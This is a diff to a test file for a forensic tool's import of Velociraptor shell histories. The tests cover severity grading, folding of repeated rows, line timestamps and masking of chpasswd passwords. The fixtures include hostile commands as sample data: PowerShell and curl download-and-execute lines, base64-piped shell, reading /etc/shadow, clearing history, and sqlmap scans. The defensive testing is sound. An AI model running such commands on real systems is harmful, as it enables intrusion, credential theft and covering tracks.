@@ -5,6 +5,10 @@ import {
 } from "../../src/analysis/velociraptorImport.js";
 import { titleEnd } from "../../src/analysis/matchedRuleNote.js";
 import { correlateEvents } from "../../src/analysis/correlate.js";
+import { parseShellHistoryFile } from "../../src/analysis/bashHistoryImport.js";
+import { runVelociraptorBulk, type BulkImportSink } from "../../src/analysis/ingest/velociraptorBulk.js";
+import type { ForensicEvent } from "../../src/analysis/stateTypes.js";
+import { leak, masked } from "./cutMaskingFixtures.js";
 
 // Mirrors public/js/dashboard-text.js's splitEventTitle: the row's displayed TITLE is everything
 // before the first " - " (or the last one before a Windows event ID, #4249); the rest collapses into the [details] panel. Tests below use this to
@@ -4721,11 +4725,11 @@ describe("parseVelociraptorJson — Linux shell history lines", () => {
     expect(shapes.pathOnly[0].description).toBe(`Velociraptor [alice.example]: ${SHELL}`);
   });
 
-  it("labels a discovery command and leaves it at Info with its text unchanged", () => {
+  it("labels a discovery command, leaves it at Info and names the account", () => {
     const [e] = parse([row("whoami")]);
     expect(e.severity).toBe("Info");
     expect(e.mitreTechniques).toContain("T1033");
-    expect(e.description).toBe(`Velociraptor [${ARTIFACT}]: whoami`);
+    expect(e.description).toBe(`Velociraptor [${ARTIFACT}] [alice.example]: whoami`);
   });
 
   it.each([
@@ -4776,15 +4780,296 @@ describe("parseVelociraptorJson — Linux shell history lines", () => {
     expect(parse([row("#1715688062"), row("#1715691267")])).toMatchObject([{ severity: "Info", count: 2 }]);
   });
 
-  it("keeps two addresses of a PowerShell history as two rows, with the text unchanged", () => {
+  it("keeps two addresses of a PowerShell history as two rows that name the account", () => {
     const ps = (host: string) => ({
       Line: `iwr http://${host}/a.ps1 | iex`,
       OSPath: "C:\\Users\\alice\\ConsoleHost_history.txt",
       _Source: "Windows.System.Powershell.PSReadline",
     });
     expect(parse([ps("203.0.113.5"), ps("198.51.100.77")]).map((e) => e.description)).toEqual([
-      "Velociraptor [Windows.System.Powershell.PSReadline]: iwr http://203.0.113.5/a.ps1 | iex",
-      "Velociraptor [Windows.System.Powershell.PSReadline]: iwr http://198.51.100.77/a.ps1 | iex",
+      "Velociraptor [Windows.System.Powershell.PSReadline] [alice]: iwr http://203.0.113.5/a.ps1 | iex",
+      "Velociraptor [Windows.System.Powershell.PSReadline] [alice]: iwr http://198.51.100.77/a.ps1 | iex",
     ]);
+  });
+
+  // #4259: Info scanner lines are raised later by the tagger, so their addresses must not fold.
+  it("keeps two Info lines that differ in an address as two rows", () => {
+    const scan = (host: string) => row(`sqlmap -u http://${host}/?id=1`);
+    const events = parse([scan("203.0.113.5"), scan("203.0.113.9")]);
+    expect(events.map((e) => [e.severity, e.description])).toEqual([
+      ["Info", `Velociraptor [${ARTIFACT}] [alice.example]: sqlmap -u http://203.0.113.5/?id=1`],
+      ["Info", `Velociraptor [${ARTIFACT}] [alice.example]: sqlmap -u http://203.0.113.9/?id=1`],
+    ]);
+  });
+
+  it("still counts one Info command typed at two zsh times on one row", () => {
+    const rows = [row(": 1715688014:0;whoami"), row(": 1715691267:0;whoami")];
+    expect(parse(rows)).toMatchObject([{ severity: "Info", count: 2 }]);
+  });
+
+  // #4275: rows of two accounts never fold, at any grade.
+  describe("two accounts (#4275)", () => {
+    const stored = (events: ReturnType<typeof parse>) =>
+      events.map((e, i) => ({ ...e, id: `e${i}`, relatedFindingIds: [], sourceScreenshots: [] }));
+    const ps = (user: string, Line: string) => ({
+      Line,
+      OSPath: `C:\\Users\\${user}\\ConsoleHost_history.txt`,
+      _Source: "Windows.System.Powershell.PSReadline",
+    });
+    const linux = (user: string, Line: string) => row(Line, { OSPath: `/home/${user}/.bash_history` });
+
+    it.each([
+      ["Linux Info", linux, "whoami"],
+      ["PowerShell Info", ps, "whoami"],
+      ["PowerShell Medium", ps, "iwr http://203.0.113.5/a.ps1 | iex"],
+    ])("keeps %s rows apart and counts one account's repeats", (_name, make, line) => {
+      const events = parse([make("alice", line), make("bob", line), make("alice", line)]);
+      expect(events.map((e) => e.count ?? 1)).toEqual([2, 1]);
+      expect(events[0].description).toContain("[alice]: ");
+      expect(events[1].description).toContain("[bob]: ");
+      expect(correlateEvents(stored(events))).toHaveLength(2);
+    });
+  });
+
+  // #4275: a line that holds its own time stands at it, as in the import of the history file.
+  describe("the time a line was typed (#4275)", () => {
+    const FILE_TIME = { Mtime: "2026-09-21T14:13:20Z", _ts: 1789999999 };
+    const TYPED = "2026-02-25T06:13:20.000Z";
+    const LATER = "2026-02-25T06:23:20.000Z";
+    const times = (rows: unknown[]) => parse(rows).map((e) => [e.description.split("]: ")[1], e.timestamp]);
+
+    it.each([
+      ["no time column", {}],
+      ["a file time and a collection time", FILE_TIME],
+    ])("dates a zsh line by its own time, with %s", (_name, extra) => {
+      expect(parse([row(`: 1772000000:0;${SHELL}`, extra)])[0].timestamp).toBe(TYPED);
+    });
+
+    it("gives the command after a bash time line that time, and only that command", () => {
+      const rows = [row("#1772000000"), row("   "), row(SHELL), row("cat /etc/shadow", FILE_TIME)];
+      expect(times(rows)).toEqual(
+        expect.arrayContaining([
+          [SHELL, TYPED],
+          ["cat /etc/shadow", FILE_TIME.Mtime],
+        ]),
+      );
+    });
+
+    it("does not carry a bash time to another file or another computer", () => {
+      const rows = [
+        row("#1772000000", { Fqdn: "h1.example" }),
+        row("history -c", { Fqdn: "h2.example" }),
+        row("cat /etc/shadow", { Fqdn: "h1.example", OSPath: "/root/.bash_history" }),
+        row("crontab -e", { Fqdn: "h1.example" }),
+      ];
+      const at = (needle: string) => parse(rows).find((e) => e.description.includes(needle))?.timestamp;
+      expect(at("history -c")).toBe("");
+      expect(at("cat /etc/shadow")).toBe("");
+      expect(at("crontab -e")).toBe(TYPED);
+    });
+
+    it("folds one command typed at two times into one row with a range", () => {
+      const rows = [row("#1772000000"), row("whoami"), row("#1772000600"), row("whoami")];
+      expect(parse(rows).find((e) => e.description.endsWith("whoami"))).toMatchObject({
+        count: 2,
+        timestamp: TYPED,
+        endTimestamp: LATER,
+      });
+    });
+
+    it.each([
+      ["zsh", [row(`: 0000000000:0;${SHELL}`, FILE_TIME)]],
+      ["bash", [row("#0000000000", FILE_TIME), row(SHELL, FILE_TIME)]],
+    ])("leaves a %s command with a zero time undated, as the file import does", (_name, rows) => {
+      expect(parse(rows).find((e) => e.severity === "High")?.timestamp).toBe("");
+    });
+
+    it.each(["4102444800", "0915148800"])("takes the time %s as the file import does", (epoch) => {
+      const text = `#${epoch}\n${SHELL}\n`;
+      const fromFile = parseShellHistoryFile(text).events[0].timestamp;
+      expect(fromFile).not.toBe("");
+      expect(parse([row(`#${epoch}`), row(SHELL)]).find((e) => e.severity === "High")?.timestamp).toBe(
+        fromFile,
+      );
+    });
+
+    it.each(["/home/alice.example/.python_history", "C:\\Users\\alice\\ConsoleHost_history.txt"])(
+      "takes no time from these shapes in %s",
+      (OSPath) => {
+        const rows = [row("#1772000000", { OSPath }), row(": 1772000000:0;cat /etc/shadow", { OSPath })];
+        expect(parse(rows).map((e) => e.timestamp)).toEqual(rows.map(() => ""));
+      },
+    );
+
+    it("pairs a time line at the end of a bulk batch with the command of the next", async () => {
+      const forensic: ForensicEvent[] = [];
+      const sink: BulkImportSink = {
+        minBytes: 0,
+        batchRows: 1,
+        beginRun: async () => 0,
+        rollback: async () => ({ forensic: 0, super: 0, tags: 0 }),
+        appendForensic: async (_c, events) => forensic.push(...events),
+        appendSuper: async (_c, events) => ({
+          retained: events.length,
+          evicted: { count: 0, setAside: 0, from: "", to: "" },
+        }),
+        openTagger: async () => null,
+        forensicMinSeverity: async () => "Low",
+        log: () => {},
+      };
+      const input = JSON.stringify([row("#1772000000"), row(SHELL)]);
+      const opts = { label: "0001_velo.json", idPrefix: "1", importedAt: "2026-09-20T07:00:00.000Z" };
+      await runVelociraptorBulk(sink, "c1", input, opts, "forensic");
+      expect(forensic.map((e) => e.timestamp)).toEqual([TYPED]);
+    });
+  });
+
+  describe("long commands that differ only near the end (#4259)", () => {
+    const HOST = "h1.example";
+    const pad = "A".repeat(700);
+    const onHost = (Line: string) => row(Line, { Fqdn: HOST });
+
+    it.each([
+      ["High", (ip: string) => `echo ${pad} | base64 -d | sh; curl http://${ip}/a | bash`],
+      ["Info", (ip: string) => `echo ${pad} ${ip}`],
+      ["High", (ip: string) => `: 1715688014:0;cat /etc/shadow ${pad} ${ip}`],
+      // The only " - " sits past the cut, so the host suffix form changes when the text is cut.
+      ["Info", (ip: string) => `echo ${pad} - ${ip}`],
+    ])("keeps two %s rows apart", (severity, line) => {
+      const events = parse([onHost(line("203.0.113.5")), onHost(line("203.0.113.9"))]);
+      expect(events).toHaveLength(2);
+      const stored = events.map((e, i) => ({
+        ...e,
+        id: `e${i}`,
+        relatedFindingIds: [],
+        sourceScreenshots: [],
+      }));
+      expect(correlateEvents(stored)).toHaveLength(2);
+      for (const [i, ip] of ["203.0.113.5", "203.0.113.9"].entries()) {
+        expect(events[i].severity).toBe(severity);
+        expect(events[i].description.length).toBeLessThanOrEqual(600);
+        expect(events[i].description).toMatch(/#[0-9a-f]{16}( -)? @ h1\.example$/);
+        expect(events[i].commandLine).toBe(line(ip).replace(/^: \d+:\d+;/, ""));
+      }
+    });
+
+    it("keeps a short row without a separate command", () => {
+      const [e] = parse([onHost("cat /etc/shadow")]);
+      expect(e.commandLine).toBeUndefined();
+      expect(e.description).toBe(`Velociraptor [${ARTIFACT}] [alice.example]: cat /etc/shadow - @ ${HOST}`);
+    });
+  });
+});
+
+// #4290: the lines a here-document gives to chpasswd, collected one row per line.
+describe("a chpasswd here-document in a collected shell history (#4290)", () => {
+  const PW = ["Zk9!", "velo", "Qx7+", "Lm4vTr2"].join("");
+  const OTHER = ["Wp3#", "velo", "Rt8=", "Hn6bVc1"].join("");
+  const LABEL = "[input of chpasswd <<EOF] ";
+  const ENTRY = `svc:${PW}`;
+  const row = (Line: string, user = "demo", host = "h1.example", file = ".bash_history") => ({
+    _Source: "Linux.Sys.BashHistory",
+    OSPath: `/home/${user}/${file}`,
+    Line,
+    Fqdn: host,
+  });
+  const parse = (rows: object[]) => parseVelociraptorJson(JSON.stringify(rows)).events;
+  const labelled = (rows: object[]) => parse(rows).filter((e) => e.description.includes("[input of"));
+  const find = (events: ReturnType<typeof parse>, text: string) =>
+    events.find((e) => e.description.includes(text))!;
+
+  it("labels the password row, which the AI then cannot read", () => {
+    const [hit] = labelled([row("chpasswd <<EOF"), row(ENTRY), row("EOF"), row("id -u")]);
+    expect(hit.description).toContain(`[demo]: ${LABEL}${ENTRY}`);
+    const sent = masked(hit.description);
+    expect(leak(sent, PW)).toBe("");
+    expect(sent).toContain("Linux.Sys.BashHistory");
+    expect(sent).toContain("[REDACTED_SECRET] - @ ");
+  });
+
+  it("changes nothing but the text of the password row", () => {
+    const rest = [row(ENTRY), row("EOF"), row("id -u")];
+    const after = parse([row("chpasswd <<EOF"), ...rest]);
+    const before = parse(rest);
+    const a = find(after, ENTRY);
+    const b = find(before, ENTRY);
+    expect(a.description).toBe(b.description.replace(ENTRY, LABEL + ENTRY));
+    expect({ ...a, description: "" }).toEqual({ ...b, description: "" });
+    expect(find(after, "id -u")).toEqual(find(before, "id -u"));
+  });
+
+  it("follows each computer, account and file apart", () => {
+    const hits = labelled([
+      row("chpasswd <<EOF"),
+      row("note:one", "ops"),
+      row("note:two", "demo", "h2.example"),
+      row("note:three", "demo", "h1.example", ".zsh_history"),
+      row(ENTRY),
+      row("chpasswd <<EOF", "ops"),
+      row(`ops:${OTHER}`, "ops"),
+      row("EOF"),
+      row("note:four"),
+      row(`two:${OTHER}`, "ops"),
+    ]);
+    expect(hits.map((e) => e.description.split(LABEL)[1]?.split(":")[0]).sort()).toEqual([
+      "ops",
+      "svc",
+      "two",
+    ]);
+  });
+
+  it("is not reset by a bash time line or a blank line", () => {
+    const hits = labelled([row("chpasswd <<EOF"), row("#1772000000"), row("  "), row(ENTRY)]);
+    expect(hits).toHaveLength(1);
+  });
+
+  it("reads zsh extended history with its continued lines", () => {
+    const [hit] = labelled([row(": 1715688014:0;chpasswd <<EOF\\"), row(`${ENTRY}\\`), row("EOF")]);
+    expect(leak(masked(hit.description), PW)).toBe("");
+  });
+
+  it("labels nothing when the rows are out of order or the file is no shell history", () => {
+    const doc = ["chpasswd <<EOF", ENTRY, "EOF"];
+    expect(labelled([...doc].reverse().map((l) => row(l)))).toEqual([]);
+    expect(labelled(doc.slice(1).map((l) => row(l)))).toEqual([]);
+    expect(labelled([row("chpasswd <<EOF"), row("ls -la"), row("note:x")])).toEqual([]);
+    for (const file of [".bashrc", ".python_history"])
+      expect(labelled(doc.map((l) => row(l, "demo", "h1.example", file)))).toEqual([]);
+  });
+
+  it("keeps the whole of a long line and labels it", () => {
+    const long = `svc:${PW}${"a".repeat(700)}`;
+    const [hit] = labelled([row("chpasswd <<EOF"), row(long)]);
+    expect(hit.commandLine).toBe(`${LABEL}${long}`);
+    expect(hit.description).toContain(`${LABEL}svc:`);
+    expect(leak(masked(hit.description), PW)).toBe("");
+  });
+
+  it("leaves a row that fits without the label uncut", () => {
+    const long = `svc:${"a".repeat(530)}`;
+    const [hit] = labelled([row("chpasswd <<EOF"), row(long)]);
+    expect(hit.description).toContain(`${LABEL}${long} - @ `);
+  });
+
+  it("follows a here-document over two batches of a bulk import", async () => {
+    const forensic: ForensicEvent[] = [];
+    const sink: BulkImportSink = {
+      minBytes: 0,
+      batchRows: 1,
+      beginRun: async () => 0,
+      rollback: async () => ({ forensic: 0, super: 0, tags: 0 }),
+      appendForensic: async (_c, events) => forensic.push(...events),
+      appendSuper: async (_c, events) => ({
+        retained: events.length,
+        evicted: { count: 0, setAside: 0, from: "", to: "" },
+      }),
+      openTagger: async () => null,
+      forensicMinSeverity: async () => "Info",
+      log: () => {},
+    };
+    const input = JSON.stringify([row("chpasswd <<EOF"), row(ENTRY)]);
+    const opts = { label: "0001_velo.json", idPrefix: "1", importedAt: "2026-09-20T07:00:00.000Z" };
+    await runVelociraptorBulk(sink, "c1", input, opts, "forensic");
+    expect(forensic.filter((e) => e.description.includes(LABEL + ENTRY))).toHaveLength(1);
   });
 });
